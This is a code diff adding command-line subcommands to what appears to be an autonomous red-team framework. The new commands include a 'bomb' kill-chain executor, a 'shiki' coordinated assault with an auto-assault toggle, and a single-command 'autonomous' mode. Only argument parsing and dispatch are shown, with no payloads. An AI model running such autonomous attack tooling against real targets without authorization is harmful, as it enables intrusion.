+    cp_query.add_argument("--top", type=int, default=5)
+    cp_query.add_argument("--json", action="store_true")
+    
+    shi = sub.add_parser("scope-hook-install", help="SCOPE HOOK: install/uninstall host-level scope enforcement")
+    shi.add_argument("action", choices=("status", "install", "uninstall"))
+    
+    # v8.5 — new capability modules
+    bomb_p = sub.add_parser("bomb", help="BOMB: autonomous kill-chain executor")
+    bomb_sub = bomb_p.add_subparsers(dest="bomb_cmd", required=True)
+    bomb_run = bomb_sub.add_parser("run", help="execute a bomb chain")
+    bomb_run.add_argument("--target", required=True)
+    bomb_run.add_argument("--url", required=True)
+    bomb_run.add_argument("--home", default=Path.home() / ".redteam")
+    bomb_run.add_argument("--chain-id", default="")
+    bomb_run.add_argument("--all", action="store_true")
+    bomb_run.add_argument("--inline", default="")
+    bomb_run.add_argument("--dry-run", action="store_true")
+    bomb_run.add_argument("--max-chains", type=int, default=5)
+    bomb_sub.add_parser("status", help="bomb state overview")
+    _bp = bomb_sub.choices["status"]
+    _bp.add_argument("--home", default=Path.home() / ".redteam")
+    bomb_sub.add_parser("reset", help="reset bomb state")
+    _bp = bomb_sub.choices["reset"]
+    _bp.add_argument("--home", default=Path.home() / ".redteam")
+    
+    shiki_p = sub.add_parser("shiki", help="SHIKI: The Command (Mandate 8)")
+    shiki_sub = shiki_p.add_subparsers(dest="shiki_cmd", required=True)
+    shiki_run = shiki_sub.add_parser("run", help="execute coordinated family assault")
+    shiki_run.add_argument("--target", required=True)
+    shiki_run.add_argument("--url", default="")
+    shiki_run.add_argument("--domain", default="")
+    shiki_run.add_argument("--home", default=Path.home() / ".redteam")
+    shiki_run.add_argument("--parallel", action="store_true")
+    shiki_run.add_argument("--dry-run", action="store_true")
+    shiki_run.add_argument("--timeout", type=int, default=120)
+    shiki_sub.add_parser("status", help="assault history")
+    _sp = shiki_sub.choices["status"]
+    _sp.add_argument("--home", default=Path.home() / ".redteam")
+    shiki_auto = shiki_sub.add_parser("auto", help="toggle auto-assault mode")
+    shiki_auto.add_argument("action", choices=("on", "off"))
+    shiki_auto.add_argument("--home", default=Path.home() / ".redteam")
+    
+    learn_p = sub.add_parser("learn", help="LEARN: autonomous learning loop")
+    learn_sub = learn_p.add_subparsers(dest="learn_cmd", required=True)
+    learn_learn = learn_sub.add_parser("update", help="learn from campaign ledgers")
+    learn_learn.add_argument("--target", help="specific campaign")
+    learn_learn.add_argument("--home", default=Path.home() / ".redteam")
+    learn_learn.add_argument("--decay-half-life", type=float, default=30.0)
+    learn_learn.add_argument("--auto", action="store_true")
+    learn_sub.add_parser("delta", help="show prior delta")
+    _lp = learn_sub.choices["delta"]
+    _lp.add_argument("--home", default=Path.home() / ".redteam")
+    learn_train = learn_sub.add_parser("train", help="alias for learn (trains planner)")
+    learn_train.add_argument("--target", help="specific campaign")
+    learn_train.add_argument("--home", default=Path.home() / ".redteam")
+    learn_train.add_argument("--decay-half-life", type=float, default=30.0)
+    learn_train.add_argument("--auto", action="store_true")
+    
+    gapp = sub.add_parser("gaps", help="GAPS: coverage gap analysis and lane completeness")
+    gapp_sub = gapp.add_subparsers(dest="gaps_cmd", required=True)
+    gapp_cov = gapp_sub.add_parser("analyze", help="full coverage analysis")
+    gapp_cov.add_argument("--target", required=True)
+    gapp_cov.add_argument("--home", default=Path.home() / ".redteam")
+    gapp_sub.add_parser("gap", help="show gap list with probes")
+    _gp = gapp_sub.choices["gap"]
+    _gp.add_argument("--target", required=True)
+    _gp.add_argument("--home", default=Path.home() / ".redteam")
+    
+    # v8.5 — PROVE: automated capability prover
+    prove_p = sub.add_parser("prove", help="PROVE: automated capability prover")
+    prove_sub = prove_p.add_subparsers(dest="prove_cmd", required=True)
+    p_run = prove_sub.add_parser("run", help="run checks and compare to baseline")
+    p_run.add_argument("--no-baseline", action="store_true")
+    prove_sub.add_parser("baseline", help="write the baseline")
+    
     # v6.0 — the 32 domain commands (5 subactions each): 40 → 200 subcommands
     for _d in DOMAINS:
         dp = sub.add_parser(_d, help=f"DOMAIN {_d}: list|show|tools|chains|plan (registry views + dry-run plans)")
@@ -7676,6 +9052,14 @@ def _domain_tools(domain: str, arsenal_reg) -> list:
     for tn, (cap, cls, plan, tpl) in arsenal_reg.items():
         if isinstance(cls, (tuple, list)) and any(c in want for c in cls):
             out.append(tn)
+    # v8.5: also fold in ARSENAL_DOMAIN tools whose classes match
+    try:
+        import arsenal_domain
+        for tn, entry in arsenal_domain.ARSENAL_DOMAIN.items():
+            if tn not in out and any(c in want for c in entry[1]):
+                out.append(tn)
+    except Exception:
+        pass
     return sorted(out)
 
 
@@ -7700,7 +9084,7 @@ def cmd_domain(a) -> int:
         rows = []
         for d in DOMAINS:
             nt = len(_domain_tools(d, _ar.ARSENAL))
-            nc = len(_domain_chains(d))
+            nc = len(_domain_chains(d, _ar.CHAINS))
             rows.append(f"  ▸ {d:10s} {nt:4d} tools · {nc:3d} chains")
         print(f"═══ {len(DOMAINS)} DOMAINS (v6.0) ═══\n" + "\n".join(rows))
         return 0
@@ -7808,6 +9192,8 @@ def _dispatch(a) -> int:
         return cmd_testers(a)
     if a.cmd == "crawl":
         return cmd_crawl(a)
+    if a.cmd == "drift":
+        return cmd_drift(a)
     if a.cmd == "takeover":
         return cmd_takeover(a)
     if a.cmd == "capabilities":
@@ -7818,6 +9204,8 @@ def _dispatch(a) -> int:
         return cmd_train(a)
     if a.cmd == "memory":
         return cmd_memory(a)
+    if a.cmd == "mnemosyne":
+        return cmd_mnemosyne(a)
     if a.cmd == "remediate":
         return cmd_remediate(a)
     if a.cmd == "watch":
@@ -7863,6 +9251,55 @@ def _dispatch(a) -> int:
         return cmd_bench(a)
     if a.cmd == "fleet":
         return cmd_fleet(a)
+    # v8.4 — autonomous improvement modules
+    if a.cmd == "chain-synthesize":
+        return cs.cmd_synthesize(a) or 0
+    if a.cmd == "error-oracle":
+        return error_oracle.main(a) or 0
+    if a.cmd == "noise-budget":
+        nb_cmd = getattr(a, "nb_cmd", None)
+        if nb_cmd == "status": return nb.cmd_status(a) or 0
+        if nb_cmd == "consume": return nb.cmd_consume(a) or 0
+        if nb_cmd == "check": return nb.cmd_check(a) or 0
+        print("noise-budget: status | consume | check", file=sys.stderr)
+        return 2
+    if a.cmd == "session-state":
+        ss_cmd = getattr(a, "ss_cmd", None)
+        if ss_cmd == "load": return ss.cmd_load(a) or 0
+        if ss_cmd == "mark": return ss.cmd_mark(a) or 0
+        if ss_cmd == "class-done": return ss.cmd_class_done(a) or 0
+        print("session-state: load | mark | class-done", file=sys.stderr)
+        return 2
+    if a.cmd == "negative-propagate":
+        return np_.cmd_propagate(a) or 0 if a.action == "propagate" else (
+            np_.cmd_build(a) or 0 if a.action == "build" else (
+                np_.cmd_check(a) or 0 if a.action == "check" else 2
+            )
+        )
+    if a.cmd == "corpus-index":
+        cp_cmd = getattr(a, "cp_cmd", None)
+        if cp_cmd == "build": return ci.cmd_build(a) or 0
+        if cp_cmd == "query": return ci.cmd_query(a) or 0
+        print("corpus-index: build | query", file=sys.stderr)
+        return 2
+    if a.cmd == "scope-hook-install":
+        scope_hook_install.main(a)
+        return 0
+    # v8.5 — new capability modules
+    if a.cmd == "bomb":
+        return bomb.main(a) or 0
+    if a.cmd == "shiki":
+        shiki.main(a)
+        return 0
+    if a.cmd == "learn":
+        return learn.main(a) or 0
+    if a.cmd == "gaps":
+        return cov.main(a) or 0
+    if a.cmd == "prove":
+        return prove.main(a) or 0
+    # v8.6: AUTONOMOUS — zero-friction single-command entry point
+    if a.cmd == "autonomous":
+        return cmd_autonomous(a) or 0
     if a.cmd in DOMAINS:
         return cmd_domain(a)
     return 2
